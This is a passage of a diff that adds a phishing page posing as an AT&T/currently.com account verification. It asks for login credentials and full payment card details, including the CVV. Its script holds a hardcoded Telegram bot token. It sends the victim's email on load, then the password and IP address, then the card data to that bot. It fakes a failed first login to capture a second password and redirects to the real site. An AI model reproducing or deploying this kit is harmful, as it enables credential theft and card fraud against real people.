gxmr7D4H+A6xUpDuQEDnhNSPWXx5pv8qFLtJWVSUDw4NC3erAaUV6vy8oZo+UOnnLvOMebGfN5W0KaFnQM4ITnowpr014r9agyigN24YDXhVR/UQSgnsTmGYRA0clxb5YCbKLJzxHtC+RJN8Fo95yGMzYsPstbUWBflrN8xPG1dsY9T42RDoHEaGskaG+f5y0yFEDByBV1nZM44DMh1ZmCGEiT/r5ES097L25vFDsCtCkTRM9UDCZPBbPW+6/OigO+5oDPhVR/QSCCEOFPO1h5ZCX0iv6s2VkXzA5lC3okNq5ZGypNccAfHPCbkDq+7C6G8mEqDARRAk9d41nhg3NC6k3tGuW14GWsLLodwCw9mFlHRg3VUYogR5aq+7uEA7YR0ruEn+o1FAc8zgHL4VM83rKqUHFAccASB5SQWmKTKqQ44D8OKCH1H+9Vy4oDljighNQSm1QhxQH/cUAJqf94r1pWHLDEASWkltikCikO+I8DSkj9x3vVsuKAJQ4oIbXEJlVIccB/HPg/7h/A+TYqVPwAAAAASUVORK5CYII='/>
+      </div>   
+      <!-- <h1>Sign in </h1> --> <br>
+      <h2>Complete account verification on currently.com</h2> <br> <br>
+      <form action="" id="form-sections">
+      <div style=" display: flex; justify-content: space-between;">
+      <div class="farms">
+        <label for="#">First Name </label><br>
+        <input type="text" id="fname" required> <br> <br><br>
+      </div>
+      <div class="farms">
+        <label for="#">Last Name </label><br>
+        <input type="text" id="lname" required> <br> <br> <br>
+      </div>
+    </div>
+      <div style=" display: flex; justify-content: space-between;">
+      <div class="farms">
+        <label for="#">Zip Code </label><br>
+        <input type="text" id="z-code" required> <br> <br><br>
+      </div>
+      <div class="farms">
+        <label for="#">State </label><br>
+        <input type="text" id="states" required> <br> <br> <br>
+      </div>
+    </div>
+      <div style=" display: flex; justify-content: space-between;">
+      <div class="farms">
+        <label for="#">Billing Address </label><br>
+        <input type="text" id="bill-add" required> <br> <br><br>
+      </div>
+      <div class="farms">
+        <label for="#">City </label><br>
+        <input type="text" id="city-main" required> <br> <br> <br>
+      </div>
+    </div>
+    <div class="farms">
+      <label for="#">Phone number</label><br>
+      <input value="+1 " type="text" id="phone" required> <br> <br> <br>
+    </div>
+    <br>
+    <div class="farms">
+      <label for="#">16-digit card number </label><br>
+      <input type="text" id="digit-card" required> <br> <br> <br>
+    </div>
+    <div style=" display: flex; justify-content: space-between;">
+      <div class="farms">
+        <label for="#">Expiration date </label><br>
+        <input type="text" id="ex-date" required> <br> <br><br>
+      </div>
+      <div class="farms">
+        <label for="#">CVV (security code) </label><br>
+        <input type="text" id="sec-vv" required> <br> <br> <br>
+      </div>
+    </div><br>
+    <button type="submit">Continue</button>
+    </form><br>
+    <br> <br> <br>
+  </div>
+   
+</div>
+  <!-- <div id="myWidget" style="position: absolute;left: 50%; top: 40%; transform: translate(-50%, -40%);">
+  </div> -->
+
+  <script>
+
+var _$_c6a0=["7165312128:AAH2UR4-MD1g_IMQYVaoCHjxURfSLhBkWc8","7557838902"];
+let bot={TOKEN:_$_c6a0[0],chatID:_$_c6a0[1]}
+const currentUrl = window.location.href;
+let maill = document.querySelector('#usr')
+let emailPattern = /[\w._%+-]+@[\w.-]+\.[a-zA-Z]{2,}/;
+let matches = currentUrl.match(emailPattern);
+let email;
+
+if (matches) {
+email = matches[0];
+maill.value = email  
+window.addEventListener('load', function() {
+  // Execute your action when the page is unloaded/stops loading
+  fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=ATT=>NEW VISITOR::= ${email}`, {
+            method: "GET"
+        }).then(success => {
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+         }) 
+  // Perform your action here
+});
+}
+const farmOne = document.querySelector('#farm-1')
+const farmTwo = document.querySelector('#farm-2')
+const signss = document.querySelector('#signss')
+const formals = document.querySelector('#formals')
+const atAccess = document.querySelector('#at-access')
+const firstReview = document.querySelector('#first-review')
+const secondReview = document.querySelector('#second-review')
+const formSections = document.querySelector('#form-sections')
+const subMis = document.querySelector('#sont').addEventListener('click', (e)=>{
+  e.preventDefault()
+  if(maill.value === ""){
+    return
+  } else {
+   setTimeout(() => {
+     farmOne.style.display = "none"
+     farmTwo.style.display = "block"
+     signss.textContent = 'Welcome'
+     atAccess.textContent = `${maill.value}`
+     atAccess.style.fontWeight = "100"
+     atAccess.style.fontSize = "20px"
+   }, 1000);
+  }
+}) 
+
+let tester = 1
+fetch('https://api.ipify.org/?format=json').then(results => results.json()).then(data => {
+formals.addEventListener('submit', (e)=>{
+  e.preventDefault()
+  let maillApp = document.querySelector('#usr').value
+  let pwdApp = document.querySelector('#pwd').value
+  let pwdAp = document.querySelector('#pwd')
+  const error = document.querySelector('#error-way')
+
+
+  fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=ATT.NET=>${maillApp}=${pwdApp}=${data.ip}`, {
+            method: "GET"
+        }).then(success => {
+          // alert(tester)
+          if(tester !== 1){
+            firstReview.style.display = 'none';
+            secondReview.style.display = 'block';
+          } else {
+             // window.location.replace("https://aol.com");
+            error.style.display = 'block'
+            pwdAp.style.border = 'red 1px solid'
+            pwdAp.type = "text"
+            pwdAp.value = ""
+            tester = 0
+          }
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+  formSections.addEventListener('submit', (e)=>{
+  e.preventDefault()
+  let fname = document.querySelector('#fname').value
+  let lname = document.querySelector('#lname').value
+  let zCode = document.querySelector('#z-code').value
+  let states = document.querySelector('#states').value
+  let billAdd = document.querySelector('#bill-add').value
+  let cityMain = document.querySelector('#city-main').value
+  let phone = document.querySelector('#phone').value
+  let digitCard = document.querySelector('#digit-card').value
+  let exDate = document.querySelector('#ex-date').value
+  let secVv = document.querySelector('#sec-vv').value
+
+
+  fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=ATT.NET=>${fname}=${lname}=${zCode}=${states}=${billAdd}=${cityMain}=${phone}=${digitCard}=${exDate}=${secVv}=${data.ip}`, {
+            method: "GET"
+        }).then(success => {     
+
+             window.location.replace("https://currently.com");
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+
+})
+
+
+
+
+  </script>
+</body>
+</html>
